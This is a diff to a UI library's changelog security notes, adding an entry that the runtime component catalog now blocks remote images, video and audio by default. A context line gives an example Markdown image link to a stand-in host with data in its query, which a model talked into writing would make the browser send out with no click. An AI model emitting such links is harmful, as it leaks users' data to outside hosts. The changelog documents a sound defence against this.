@@ -16,6 +16,7 @@ item (see `ROADMAP.md`, Week 4).
 ### Security
 
 - `Markdown` and `StreamingMarkdown` load images only from the app's own site by default: a path without a query. An image on another site becomes a link with its alt text, and a video or YouTube URL never plays. Before, `![](https://any-host/a.mp4?d=…)` in text a model was talked into writing made the browser call that host with no click. Pass `allowImage` to allow the hosts you trust; an app that shows remote images in Markdown needs it.
+- The runtime catalog (`CatalogRenderer`, json-render and A2UI) loads images and videos only from the app's own site by default too, in Once UI's catalog and in A2UI's basic one, audio included. A refused one is reported to `onIssue`. `createOnceComponents`, `createOnceA2uiCatalog` and the new `createOnceBasicCatalog` take `allowImage`; an app whose agent shows images from a CDN needs it.
 - `StyleScope` and `ThemeInit` check the names they write into their stylesheet (font roles, scale steps) as they already checked the values, so a stored config cannot close the rule. `Logo` and `Kbar` pass `href` through the same check as every other link.
 
 ### Added
